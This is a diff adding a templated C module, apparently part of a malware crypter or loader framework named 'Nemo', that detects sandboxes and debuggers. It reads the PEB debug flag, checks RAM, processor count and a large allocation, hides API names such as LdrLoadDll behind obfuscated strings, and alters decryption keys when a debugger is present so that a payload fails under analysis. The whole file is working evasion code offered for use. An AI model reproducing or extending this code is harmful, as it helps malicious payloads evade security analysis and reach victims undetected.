@@ -1,0 +1,154 @@
+#!name##Nemo_Sector_C
+#!itemType##sfile
+#!info##Mini-module. Checks whether the runtime environment is a sandbox. Sector C file.
+#!lang##c
+#!addNameComp##True
+#!Var##SECTOR_klen##3##Sector encode key length.##int
+#!Var##SECTOR_rand##1##Randomize sector##int
+#!preRT##_SECTOR##NemoShadow##SECTOR_rand##SECTOR_klen
+
+{% set _SECTOR_K32 = ["Kernel32.dll", "kernel32.dll", "KERNEL32.dll", "KERNEL32.DLL"] %}
+
+#include "sector.h"
+
+#include <stdio.h>
+
+{{ _SECTOR.funcPartData("sector_ekey", _SECTOR.showKeyHex()) }}
+
+{{ _SECTOR.funcPartData("sector_str_key", _SECTOR.showStrKeyHex()) }}
+
+
+
+{{_SECTOR.funcRvaExpTab("sector_food_RvaExpTab")}}
+
+{{_SECTOR.funcInMemModList("sector_food_ModList")}}
+
+{{_SECTOR.shadowList(_SECTOR_K32, "sector_food_k32")}}
+
+{{_SECTOR.funcPartData("sector_ntdll", _SECTOR.shadowText("ntdll.dll"))}}
+
+
+{{_SECTOR.funcPartData("sector_MultiByteToWideChar", _SECTOR.shadowText("MultiByteToWideChar"))}}
+
+{{_SECTOR.funcPartData("sector_LdrLoadDll", _SECTOR.shadowText("LdrLoadDll"))}}
+
+
+{{_SECTOR.funcPartData("sector_GetActiveProcessorCount", _SECTOR.shadowText("GetActiveProcessorCount"))}}
+
+{{_SECTOR.funcPartData("sector_GlobalMemoryStatusEx", _SECTOR.shadowText("GlobalMemoryStatusEx"))}}
+
+
+
+// -----------------------------------------------
+
+uint8_t sector_fCheckDebug(pNEMO_BACKPACK bag) {
+    void *peb = bag->GetPEB(bag);
+    uint8_t *check = (char*)peb + 0x02;
+    return *check;
+}
+
+DWORD sector_fGetProcNum(pNEMO_BACKPACK bag) {
+    void *k32 = bag->FindDll(bag->RAW_k32->raw, bag);
+    NTypeGetActiveProcessorCount gproc = bag->GetFuncFFood(sector_GetActiveProcessorCount, k32, bag);
+    if (!gproc) {
+        return 0;
+    }
+    return gproc();
+}
+
+uint16_t sector_fGetMemoryMb(pNEMO_BACKPACK bag) {
+    void *k32 = bag->FindDll(bag->RAW_k32->raw, bag);
+    NTypeGlobalMemoryStatusEx mem_status = bag->GetFuncFFood(sector_GlobalMemoryStatusEx, k32, bag);
+    if (!mem_status) {
+        return 0;
+    }
+    MEMORYSTATUSEX mstat;
+    mstat.dwLength = sizeof(MEMORYSTATUSEX);
+    BOOL result = mem_status(&mstat);
+    if (result == 0) {
+        return 0;
+    }
+    uint16_t ret_mem = mstat.ullTotalPhys / (1024 * 1024);
+    return ret_mem;
+}
+
+uint8_t sector_fMallocTest(pNEMO_BACKPACK bag) {
+    DWORDLONG buff_size = (DWORDLONG)SECTOR_TEST_MALLOC_SIZE * 1024 * 1024;
+    uint32_t *buff = malloc(buff_size);
+    if (!buff) {
+        return 0;
+    }
+    for (int i=0; i<SECTOR_TEST_MALLOC_SIZE; i++) {
+        memset((char*)buff + (i * SECTOR_MEGA_BYTE), 0, SECTOR_MEGA_BYTE);
+    }
+    return 1;
+}
+
+uint8_t sector_CheckThisEnv(pNEMO_BACKPACK target_bag, NTYPE_FoodFunc ek_data, NTYPE_FoodFunc sk_data, pNEMO_BACKPACK sector_bag) {
+    printf("[SECTOR] --------- CHECK ENV ----------- \n");
+    printf("[SECTOR] Check Debug....\n");
+    uint8_t flag_malloc = SECTOR_FLAG_TEST_MALLOC;
+    pNEMO_FOOD_DATA ekey_data = ek_data();
+    pNEMO_FOOD_DATA strkey_data = sk_data();
+    int kdata_id = 0;
+    target_bag->MorphKey(sector_fCheckDebug(sector_bag), target_bag->EKEY, target_bag);
+    target_bag->MorphKey(sector_fCheckDebug(sector_bag), target_bag->STR_KEY, target_bag);
+    printf("[SECTOR] Check Memory...\n");
+    printf("[SECTOR] Memory Limit: %d MB.\n", SECTOR_MEMORY_LIMIT);
+    uint16_t limem = sector_fGetMemoryMb(sector_bag);
+    if (limem == 0) {
+        printf("[SECTOR] ERROR: Get memory RAM.\n");
+        goto LABEL_RET_NULL;
+    }
+    printf("[SECTOR] Memory RAM: %d MB.\n", limem);
+    if (limem < SECTOR_MEMORY_LIMIT) {
+        printf("[CYRAX] [!!] FIND SANDBOX [!!]\n");
+        goto LABEL_RET_NULL;
+    }
+    target_bag->AddKeyPart(ekey_data->data[kdata_id], target_bag);
+    target_bag->AddStrKeyPart(strkey_data->data[kdata_id], target_bag);
+    kdata_id++;
+    
+    printf("[SECTOR] Check Proc count....\n");
+    DWORD liproc = sector_fGetProcNum(sector_bag);
+    printf("[SECTOR] PROCESSORS COUNT: %d.\n", liproc);
+    if (liproc < SECTOR_PROCESSOR_LIMIT) {
+        printf("[SECTOR] [!!] FIND SANDBOX [!!]\n");
+        goto LABEL_RET_NULL;
+    }
+    if (flag_malloc > 0) {
+        printf("[SECTOR] MALLOC TEST <%d MB>......\n", SECTOR_TEST_MALLOC_SIZE);
+        uint8_t mtest = sector_fMallocTest(target_bag);
+        if (mtest == 0) {
+            printf("[SECTOR] Malloc Test Failed. \n");
+            printf("[SECTOR] [!!] FIND SANDBOX [!!]\n");
+            goto LABEL_RET_NULL;
+        }
+        printf("[SECTOR] MALLOC TEST COMPLETE.\n");
+    }
+
+    printf("[SECTOR] --------- CHECK END --------------\n");
+    ekey_data->clear(ekey_data);
+    strkey_data->clear(strkey_data);
+    return 1;
+
+    LABEL_RET_NULL:
+        ekey_data->clear(ekey_data);
+        strkey_data->clear(strkey_data);
+        return 0;
+
+}
+
+
+pNEMO_BACKPACK sector_BuildBag(void) {
+    pNEMO_BACKPACK bag = nemo_MakeEmptyBag(4096, 512);
+    bag->UpdateEkey2(sector_ekey, bag);
+    bag->UpdateStrKey2(sector_str_key, bag);
+    bag->UpdateRaw(sector_food_RvaExpTab, bag->RAW_rva_exp_tab, bag);
+    bag->UpdateRaw(sector_food_ModList, bag->RAW_imem_mod_list, bag);
+    bag->FindRaw(sector_food_k32, bag->RAW_k32, bag);
+    bag->UpdateRaw(sector_ntdll, bag->RAW_ntdll, bag);
+    bag->UpdateRaw(sector_MultiByteToWideChar, bag->RAW_mbyte2wchar, bag);
+    bag->UpdateRaw(sector_LdrLoadDll, bag->RAW_load_ldr, bag);
+    return bag;
+}
